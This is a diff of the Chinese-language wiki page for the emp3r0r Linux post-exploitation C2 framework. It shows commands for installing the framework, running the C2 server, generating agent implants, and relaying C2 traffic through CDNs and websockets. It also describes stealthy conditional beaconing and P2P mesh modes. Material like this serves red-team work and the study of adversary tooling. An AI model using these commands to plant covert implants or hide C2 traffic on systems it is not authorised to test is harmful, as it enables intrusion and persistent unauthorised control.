@@ -13,10 +13,11 @@
 
 > [!TIP]
 > **探索更多**：
-> - [可自定义传输](Customizable-Transport-(zh‐CN))：详细了解 C2 路径和流量整形。
-> - [模块](Modules-(zh‐CN))：了解可扩展的模块系统和 Linux BOF 支持。
-> - [Linux Stager](Linux-Stager-(zh‐CN))：关于标准和 shellcode stager 的详细指南。
-> - [终端 UI](Terminal-UI-(zh‐CN))：掌握 emp3r0r 控制台。
+>
+> - [可自定义传输](<Customizable-Transport-(zh‐CN)>)：详细了解 C2 路径和流量整形。
+> - [模块](<Modules-(zh‐CN)>)：了解可扩展的模块系统和 Linux BOF 支持。
+> - [Linux Stager](<Linux-Stager-(zh‐CN)>)：关于标准和 shellcode stager 的详细指南。
+> - [终端 UI](<Terminal-UI-(zh‐CN)>)：掌握 emp3r0r 控制台。
 
 ---
 
@@ -25,13 +26,12 @@
 > [!IMPORTANT]
 > **会话一致性**：请务必统一 C2 部署版本与`~/.emp3r0r`会话文件，以避免基础设施失效。
 
-
 ### 选项 1：快速安装（推荐）
 
 此脚本会自动下载源代码，安装依赖项（包括 Go 和 Zig），构建并安装 emp3r0r。
 
 ```bash
-curl -sL https://raw.githubusercontent.com/jm33-m0/emp3r0r/master/install.sh | bash
+curl -sSL https://raw.githubusercontent.com/jm33-m0/emp3r0r/refs/heads/v4/install.sh | bash
 ```
 
 ### 选项 2：从源码构建
@@ -48,7 +48,6 @@ cd emp3r0r/core
 ./build.sh --install
 ```
 
-
 ### 自定义安装
 
 默认情况下，emp3r0r 安装到 `/usr/local/bin` 和 `/usr/local/lib/emp3r0r`。
@@ -63,7 +62,6 @@ export PREFIX=/custom/path
 ### 启动 C2 UI
 
 确保已安装 `tmux` 以查看终端 UI。首次运行时，会生成服务器证书，需要输入 C2 服务器的名称。
-
 
 ---
 
@@ -90,24 +88,28 @@ emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 如有必要，将 `<C2_PUBLIC_IP>` 替换为您的服务器 IP：
 
 ```bash
-emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
+emp3r0r client --c2-port 12345 \
+    --server-wg-key 'server_wg_pubkey...' \
+    --server-wg-ip '10.10.0.1' \
+    --operator-wg-ip '10.10.0.2' \
+    --operator-wg-key 'operator_wg_private_key...' \
+    --c2-host <C2_PUBLIC_IP>
 ```
 
-### 生成 Agent 可执行文件（启用条件 C2）
+### 生成 Agent 可执行文件
 
-在控制台使用 `generate` 并设置指示器 URL + 非零等待窗口，只有当指示器在线时才连 C2。
+在控制台使用 `generate` 构建 payload，并按需设置传输与 mesh 参数。
 
 ```bash
 # 在 emp3r0r 控制台
-generate --type linux_executable --arch amd64 \
-	--indicator https://example.com/ok.txt \
-	--indicator-wait-min 60 --indicator-wait-max 180
+generate --type linux_executable --arch amd64
 ```
 
-- `--indicator`：agent 在连 C2 前轮询的 URL。
-- `--indicator-wait-min/--indicator-wait-max`：随机回退区间；**wait-max 必须 > 0**，否则条件 C2 不生效。
 - **P2P Mesh**：使用 `--p2p` 启用 mesh 栈，用于对等节点发现和中继。
-- **网关模式 (Gateway Mode)**：使用 `--direct-c2` 同时启用 P2P、直接 C2 访问和预检。
+- **条件 C2**：在 `emp3r0r.json` 中配置 `PreflightURL`、`PreflightIntervalMin`、`PreflightIntervalMax`。
+- **网关模式 (Gateway Mode)**：使用 `--p2p --direct-c2`。
+- **静默节点模式 (Silent Node)**：使用 `--p2p --peers <gateway_ip:gossip_port>`（至少一个引导节点）。
+- **Mesh 传输**：使用 `--p2p-transport mtls`（默认）或 `--p2p-transport kcp`。
 - 可按需叠加 `--proxy`、`--cdn`、`--kcp` 等；更多见 `generate -h`。
 
 生成的 agent 二进制保存在 `~/.emp3r0r`（默认工作区）。
@@ -126,7 +128,7 @@ set DOWNLOAD_PORT 8080
 run
 ```
 
-有关使用和自定义 stager 的详细说明，请参阅 [Linux Stager](Linux-Stager-(zh‐CN)) 页面。
+有关使用和自定义 stager 的详细说明，请参阅 [Linux Stager](<Linux-Stager-(zh‐CN)>) 页面。
 
 ---
 
@@ -223,18 +225,29 @@ location /emp3r0r {
 生成 agent 时，使用您的域名作为 C2 服务器地址。例如，如果您使用的是 Cloudflare：
 
 ```bash
-generate --cc wss://yourcdn.com/emp3r0r
+generate --cc your.domain.com --cdn wss://yourcdn.com/emp3r0r
 ```
 
-#### 运行带有 CDN 支持的 C2 服务器
+#### 运行带有 CDN 支持的 C2 服务器（仅 websocket 包装）
 
 在您的 C2 服务器上，使用以下命令启用 CDN 支持：
 
 ```bash
-emp3r0r -cdn2proxy 9000
+emp3r0r --cdn2proxy 9000
 ```
 
 这里，`9000` 是 websocket 服务器的监听端口。
+
+### 通过 plain_http 使用 CDN（无需 websocket 桥）
+
+你也可以直接通过 CDN/反向代理转发 HTTP/1.1 包装通道：
+
+```bash
+generate --type linux_executable --arch amd64 --cc your.domain.com \
+    --c2-channel-mode plain_http
+```
+
+该模式下不需要 `--cdn2proxy`。
 
 ### 上游代理 (Upstream Proxy)
 
@@ -252,15 +265,17 @@ emp3r0r agent 可以通过上游代理（包括 HTTP 或 SOCKS 代理）连接�
 条件 C2（混合模式）将 agent 的通信行为从持久连接（流模式 Stream Mode）转变为专门的信标模式（Beaconing Pattern）。Agent 不会保持与 C2 服务器的持续连接，而是定期检查一个“预检 (Preflight)”URL（例如 CDN 上的特定资源或沦陷的站点），以查看是否应该“唤醒”。
 
 **为什么要使用它**：
+
 1.  **隐蔽性**：极大地减少网络噪音。空闲的 agent 仅发出不频繁、看似无害的 HTTP 请求（预检检查）。
 2.  **安全性**：即使 C2 服务器离线或被屏蔽，agent 仍保持休眠和安全状态，仅在满足条件时尝试连接。
 3.  **混合效率**：当操作员在线并需要工作时，agent 切换到**流模式**（HTTP2 持久连接）以实现实时响应。当操作员断开连接时，agent 自动切换回隐蔽的信标模式。
 
 **工作原理**：
+
 1.  **信标 (Beaconing)**：agent 以随机间隔（由 `PreflightIntervalMin` 和 `PreflightIntervalMax` 定义）向配置的 `PreflightURL` 发送 `PreflightRequest`。
 2.  **验证**：
-    *   **独立模式**：如果使用 `emp3r0r-preflight` 工具，它总是返回“允许”。
-    *   **集成模式**：C2 服务器检查**当前是否有任何操作员连接**。如果有，则返回成功。
+    - **独立模式**：如果使用 `emp3r0r-preflight` 工具，它总是返回“允许”。
+    - **集成模式**：C2 服务器检查**当前是否有任何操作员连接**。如果有，则返回成功。
 3.  **激活**：成功后，agent 建立完整的 C2 隧道。失败/超时（无操作员）则重新进入休眠。
 
 - **配置**：在 `emp3r0r.json` 中设置 `PreflightURL`、`PreflightIntervalMin` 和 `PreflightIntervalMax`。
@@ -279,8 +294,6 @@ Agent 可以形成安全、去中心化的 mesh 网络，使用 gossip 协议 (m
 ### 基于 HTTPS 的 DNS (DoH)
 
 Agent 可以使用基于 HTTPS 的 DNS 来安全地解析 C2 连接的域名。
-
-
 
 ## 高级特性
 
@@ -320,5 +333,5 @@ set target 192.168.1.10
 使用您的域名作为 C2 服务器，并在生成 agent 时指定 CDN 代理：
 
 ```bash
-generate --cc wss://yourcdn.com/emp3r0r
+generate --cc your.domain.com --cdn wss://yourcdn.com/emp3r0r
 ```
